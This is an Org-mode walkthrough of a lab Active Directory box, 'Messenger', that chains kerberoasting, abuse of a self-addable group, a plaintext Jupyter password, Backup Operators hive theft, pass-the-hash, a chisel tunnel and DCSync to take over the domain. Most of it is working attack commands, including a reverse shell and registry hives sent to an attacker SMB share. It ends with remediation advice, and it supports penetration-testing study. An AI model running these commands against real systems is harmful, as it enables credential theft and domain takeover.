@@ -1,0 +1,393 @@
+#+TITLE: Messenger
+#+AUTHOR:
+#+DATE: 2026-12-19
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+A medium Active Directory lab (domain =SERN.local=, three hosts) played as an
+assumed breach: I'm handed one low-priv user (=kyoma=) and have to reach Domain
+Admin. There is no single CVE — it's a long chain where every host leaks the
+key to the next. I kerberoast =svc_backup=, abuse a self-serviceable group
+membership to earn write access to =FILESRV01=, and find a Jupyter config with
+a *plaintext* notebook password that belongs to =Nae=. On =FILESRV01=,
+=svc_backup= turns out to be a *local Backup Operators* member, which is SAM/
+SYSTEM exfiltration via =reg.py= — no =SeBackupPrivilege= in the token needed.
+Pass-the-hash lands me on =MSGSRV01= as =Moeka=, whose reminders file leaks a
+password for a chat app — *Output Messenger* — listening only on internal
+ports. I tunnel in with chisel, read a helpdesk room that leaks =Braun='s
+creds, and =Braun= has *WriteDacl on the domain* → grant myself DCSync →
+secretsdump the whole domain → pass-the-hash the Administrator onto =DC01=.
+
+The theme: no box in the chain is hard on its own; each is a deposit of a
+credential or a right that unlocks the next. The real lesson is operational —
+service accounts that kerberoast, groups that members can add themselves to,
+plaintext secrets in config, and a non-tier0 principal holding =WriteDacl= on
+the domain root.
+
+* The chain
+#+begin_example
+kyoma  (assumed-breach standard user)
+   │  spray → 3 hosts in SERN.local; kerberoast svc_backup
+   ▼
+svc_backup  (TGS cracked offline; self-add to "File Management" group)
+   │  bloodyAD add self to group → READ/WRITE on FILESRV01 shares
+   ▼
+DEV share  (ipython_notebook_config.py → plaintext Jupyter password)
+   │  spray that password → hits Nae (WinRM on FILESRV01)
+   ▼
+Nae  (shell on FILESRV01) → RunasCs as local svc_backup
+   │  svc_backup ∈ local Backup Operators → reg.py SAM+SYSTEM → secretsdump
+   ▼
+Moeka  (domain hash; pass-the-hash → WinRM on MSGSRV01)
+   │  reminders.xls → Output Messenger creds (internal-only ports)
+   ▼
+Output Messenger as Moeka  (chisel port-forward → web :14123)
+   │  Helpdesk chat room leaks domain-join creds → valid for Braun
+   ▼
+Braun  (WriteDacl on the domain → DCSync)
+   │  dacledit.py → secretsdump.py → full NTDS
+   ▼
+Administrator (PtH) → DC01 → domain compromised
+#+end_example
+
+* Scope
+- Domain: =SERN.local= · hosts: =DC01= (Domain Controller), =FILESRV01=
+  (file server), =MSGSRV01= (messaging server). Addresses are =$ip= / per-host
+  variables throughout.
+- OS: Windows / Active Directory, assumed breach.
+- Starting creds: =kyoma:FutureGadget17=.
+
+#+begin_src sh
+export dc=<dc01_ip>
+export fs=<filesrv01_ip>
+export msg=<msgsrv01_ip>
+echo "$dc  SERN.local DC01.SERN.local DC01" | sudo tee -a /etc/hosts
+#+end_src
+
+Kerberos cares that name resolution matches the SPNs, so =DC01= goes into
+=/etc/hosts= before anything Kerberos-related.
+
+* Recon
+A port scan is skipped in the source material, but *do run one* — never
+assume the service surface on a graded exam. A DC + file server + messaging
+server will expose the usual AD surface (53, 88, 135, 139/445, 389/636,
+3268/3269, 5985) plus whatever the messaging app binds.
+
+#+begin_src sh
+nmap -p- -sC -sV --min-rate 2000 -oA messenger_full $dc
+#+end_src
+
+* Enumeration — spraying the assumed-breach creds
+With one valid domain user, the first move is to see where those creds are
+accepted and lay out the domain. Spraying =kyoma= across the subnet reveals
+three machines joined to =SERN.local=.
+
+#+begin_src sh
+# which hosts accept the creds / live in the domain
+nxc smb $dc $fs $msg -u 'kyoma' -p 'FutureGadget17'
+#+end_src
+
+Enumerate shares on each host. =FILESRV01= exposes non-default =DEV= and =HR=
+shares, but =kyoma= has *no access* to them yet — note them and come back.
+
+#+begin_src sh
+nxc smb $fs -u 'kyoma' -p 'FutureGadget17' --shares
+#+end_src
+
+Pull the user list and keep it — it feeds both password spraying and
+BloodHound target selection:
+
+#+begin_src sh
+nxc smb $dc -u 'kyoma' -p 'FutureGadget17' --users-export users.txt
+#+end_src
+
+Collect the graph. Mark =kyoma= as owned once it's ingested.
+
+#+begin_src sh
+nxc ldap $dc -u 'kyoma' -p 'FutureGadget17' \
+    --bloodhound --collection All --dns-server $dc
+#+end_src
+
+Start BloodHound CE and upload the zip.
+
+* Kerberoasting — svc_backup
+Any authenticated domain user can request a TGS for any account with an SPN;
+the encrypted portion is keyed off the service account's password hash, so a
+weak password cracks offline. BloodHound's *Kerberoastable users* view flags
+=svc_backup= as a service account.
+
+#+begin_src sh
+GetUserSPNs.py 'SERN.local'/'kyoma':'FutureGadget17' -dc-ip $dc \
+    -request -outputfile kerberoast.txt
+#+end_src
+
+** The clock-skew trap
+First attempt dies with:
+
+#+begin_example
+Kerberos SessionError: KRB_AP_ERR_SKEW (Clock skew too great)
+#+end_example
+
+Kerberos rejects tickets when the attacker clock drifts more than ~5 minutes
+from the KDC. Sync to the DC and retry — this comes up on nearly every AD box,
+so fix it reflexively:
+
+#+begin_src sh
+sudo ntpdate $dc        # or: sudo rdate -n $dc
+GetUserSPNs.py 'SERN.local'/'kyoma':'FutureGadget17' -dc-ip $dc \
+    -request -outputfile kerberoast.txt
+#+end_src
+
+Crack the TGS-REP offline (hashcat mode 13100):
+
+#+begin_src sh
+hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt
+# → svc_backup:<snip>
+#+end_src
+
+Re-spraying =svc_backup='s password across the domain yields no *new* access by
+itself — the value of this account is its *outbound rights*, not a login.
+
+* svc_backup — self-service into "File Management"
+BloodHound's outbound object control for =svc_backup= shows it can *add itself*
+to the =File Management= group. The group has no obvious privilege of its own,
+but the name is a strong hint that membership maps to ACLs on =FILESRV01=.
+Worth the one-command test.
+
+#+begin_src sh
+bloodyAD --host $dc -d SERN.local -u 'svc_backup' -p '<snip>' \
+    add groupMember 'File Management' 'svc_backup'
+#+end_src
+
+Re-check the shares as =svc_backup=: now =READ,WRITE= on =C$=, =DEV= and =HR=.
+
+#+begin_src sh
+nxc smb $fs -u 'svc_backup' -p '<snip>' --shares
+#+end_src
+
+#+begin_note
+Group membership *is* the privilege here. A group that looks inert in
+BloodHound (no edges) can still carry share ACLs that BloodHound doesn't graph.
+When an account can add itself to a group whose name maps to a resource, test
+the resource — the cost is one command.
+#+end_note
+
+* Nae — plaintext Jupyter password in DEV
+=HR= holds only documents. =DEV= holds Jupyter notebooks, a "Modeling and
+Simulation in Python" PDF (they're modeling physics in Python), and —
+interesting — an =ipython_notebook_config.py=.
+
+#+begin_src sh
+smbclient //$fs/DEV -U 'SERN.local/svc_backup%<snip>'
+# smb: \> mget *
+#+end_src
+
+The config sets up a Jupyter Notebook password, and it's sitting there in
+cleartext:
+
+#+begin_example
+c.NotebookApp.password = '<plaintext password>'
+#+end_example
+
+Spray that password and it lands on =Nae=. Testing it across protocols shows
+=Nae= has WinRM:
+
+#+begin_src sh
+nxc smb   $fs -u users.txt -p '<jupyter_pw>' --continue-on-success
+nxc winrm $fs -u 'Nae' -p '<jupyter_pw>'    # (Pwn3d!)
+#+end_src
+
+Shell on =FILESRV01= as =Nae=:
+
+#+begin_src sh
+evil-winrm -i $fs -u 'Nae' -p '<jupyter_pw>'
+#+end_src
+
+* svc_backup on FILESRV01 — abusing Backup Operators
+=Nae='s own privileges are unremarkable. But the =C:\Users\= folder shows
+=svc_backup= is a *local* user on this machine. Pivot into it with =RunasCs=.
+
+#+begin_note
+=svc_backup= being a *local* member of =Backup Operators= on =FILESRV01=
+wouldn't appear in BloodHound — BloodHound graphs the *domain*, not local group
+memberships. Always check =whoami /all= and local groups after every foothold.
+#+end_note
+
+Upload =RunasCs.exe=, start a listener, and spawn a reverse shell as the local
+=svc_backup=:
+
+#+begin_src sh
+# attacker
+nc -lvnp 4444
+#+end_src
+
+#+begin_src powershell
+# on FILESRV01 via Nae's WinRM
+upload RunasCs.exe
+./RunasCs.exe svc_backup '<snip>' cmd.exe -r <attacker_ip>:4444
+#+end_src
+
+Confirm the context:
+
+#+begin_src powershell
+whoami /all
+# → BUILTIN\Backup Operators  (local, not domain)
+#+end_src
+
+** reg.py instead of fixing the token
+The spawned shell doesn't carry =SeBackupPrivilege= enabled, so a local
+=reg save= of the hives would fail. Rather than wrestle the token, use
+=reg.py= (Impacket) with =svc_backup='s creds to read =SAM= and =SYSTEM=
+remotely and drop them on an attacker-side SMB share.
+
+#+begin_note
+*Backup Operators* can read any file via the backup API, including the locked
+=SAM=/=SYSTEM= hives. =reg.py= authenticates as the account and uses the remote
+registry's save-key over SMB, so the privilege is exercised server-side — you
+don't need the privilege *enabled in your interactive token*, only membership
+in the group.
+#+end_note
+
+#+begin_src sh
+# attacker: stand up a writable SMB share
+smbserver.py share ./share -smb2support -username op -password op
+#+end_src
+
+#+begin_src sh
+reg.py 'SERN.local'/'svc_backup':'<snip>'@$fs save \
+    -keyName 'HKLM\SAM'    -o '\\<attacker_ip>\share'
+reg.py 'SERN.local'/'svc_backup':'<snip>'@$fs save \
+    -keyName 'HKLM\SYSTEM' -o '\\<attacker_ip>\share'
+#+end_src
+
+Dump the local secrets:
+
+#+begin_src sh
+secretsdump.py -sam SAM -system SYSTEM LOCAL
+# → local account NT hashes (incl. Moeka's, cached/stored on this host)
+#+end_src
+
+* Moeka — pass-the-hash onto MSGSRV01
+From earlier enumeration =Moeka= is a domain user. Her hash doesn't crack, but
+pass-the-hash works: sprayed across protocols, =Moeka= can WinRM to
+=MSGSRV01=.
+
+#+begin_src sh
+nxc winrm $msg -u 'Moeka' -H '<nt_hash>'    # (Pwn3d!)
+evil-winrm -i $msg -u 'Moeka' -H '<nt_hash>'
+#+end_src
+
+Her files hold a =reminders.xls=. Download and open it (LibreOffice) — it lists
+credentials, one explicitly annotated as being *for computer and chat*.
+
+#+begin_src powershell
+# on MSGSRV01
+download C:\Users\Moeka\...\reminders.xls
+#+end_src
+
+* Output Messenger — reaching the internal web port
+=C:\Program Files\= has an =Output Messenger= folder. =netstat -ano= shows
+internal listeners that never appeared in the external scan:
+
+#+begin_src powershell
+netstat -ano
+#+end_src
+
+Output Messenger's own docs explain the ports (server/web/API):
+=https://support.outputmessenger.com/connect-to-server-from-internet/=. The web
+console is the one we want.
+
+** chisel port-forward
+The web port is bound internally, so forward it through =Moeka='s session.
+
+#+begin_src sh
+# attacker
+./chisel server -p 8080 --reverse
+#+end_src
+
+#+begin_src powershell
+# on MSGSRV01
+upload chisel.exe
+./chisel.exe client <attacker_ip>:8080 R:14123:127.0.0.1:14123
+#+end_src
+
+Browse to =http://127.0.0.1:14123=, hit the Output Messenger login, and use
+=Moeka='s credentials from =reminders.xls=. We're in as =Moeka=.
+
+* Braun — creds leaked in a chat room
+Inside Output Messenger, the *Helpdesk* chat room has a guide on joining a
+computer to the domain, with credentials attached. Test them against the DC:
+
+#+begin_src sh
+nxc smb $dc -u 'Braun' -p '<snip>'      # valid
+#+end_src
+
+Valid for domain user =Braun=.
+
+* Braun — WriteDacl on the domain → DCSync
+BloodHound's outbound object control for =Braun= shows *WriteDacl on the domain
+object itself*. That's a straight line to DCSync: with =WriteDacl= on the
+domain root I can write an ACE granting my own principal the two replication
+extended rights (=DS-Replication-Get-Changes= and =…-All=), which is exactly
+what DCSync needs.
+
+#+begin_src sh
+# grant Braun (or kyoma) DCSync rights on the domain
+dacledit.py -action write -rights DCSync -principal 'Braun' \
+    -target-dn 'DC=SERN,DC=local' \
+    'SERN.local'/'Braun':'<snip>' -dc-ip $dc
+#+end_src
+
+Replicate every credential off the DC via DRSUAPI:
+
+#+begin_src sh
+secretsdump.py 'SERN.local'/'Braun':'<snip>'@$dc
+# → full NTDS: Administrator, krbtgt, every domain principal
+#+end_src
+
+* Domain compromised
+Pass-the-hash the built-in Administrator onto =DC01=:
+
+#+begin_src sh
+nxc smb $dc -u 'Administrator' -H '<nt_hash>'   # (Pwn3d!)
+evil-winrm -i $dc -u 'Administrator' -H '<nt_hash>'
+#+end_src
+
+The =krbtgt= hash from the NTDS dump is also enough to forge Golden Tickets for
+persistent domain-wide access. Domain fully compromised.
+
+* Lessons
+- *Fix clock skew reflexively.* =KRB_AP_ERR_SKEW= stalls kerberoasting and
+  every other Kerberos step; =ntpdate $dc= / =rdate -n $dc= before you touch
+  Kerberos.
+- *Self-serviceable groups are privilege.* An account that can add itself to a
+  group gains whatever that group holds — even ACLs BloodHound never graphs.
+  Test the named resource.
+- *Local group membership ≠ domain.* BloodHound shows the domain only. A local
+  =Backup Operators= membership on one host is invisible in the graph but is
+  SAM/SYSTEM exfiltration — enumerate =whoami /all= and local users after every
+  foothold.
+- *Backup Operators doesn't need the privilege enabled in your token.* =reg.py=
+  exercises the backup right server-side; don't waste time improving a shell
+  when an Impacket remote path works.
+- *Plaintext secrets in config files are the quiet killer* — a Jupyter config
+  password mapped straight onto a domain user.
+- *Internal-only services hide from your external scan.* =netstat -ano= after
+  a shell, then tunnel what matters (chisel port-forward to the app's web
+  port).
+- *WriteDacl on the domain is game over* — it's one =dacledit= away from
+  DCSync.
+
+* Remediation
+- Put SPN-bearing service accounts on gMSA / PAM-managed rotation to kill
+  kerberoasting; keep their passwords long and random.
+- Audit group ACLs so no non-admin can add itself to a group that grants share
+  or host access; review what =File Management= actually confers.
+- Never store Jupyter/app passwords in cleartext config on a readable share.
+- Scope =Backup Operators= membership to tier-appropriate accounts only; it is
+  effectively local admin.
+- Don't paste credentials into chat rooms / reminders files; treat the
+  messaging server as in-scope and patch/segment it.
+- Tightly restrict who holds =WriteDacl=/=WriteOwner= on the domain object —
+  no non-tier0 principal should ever have it.
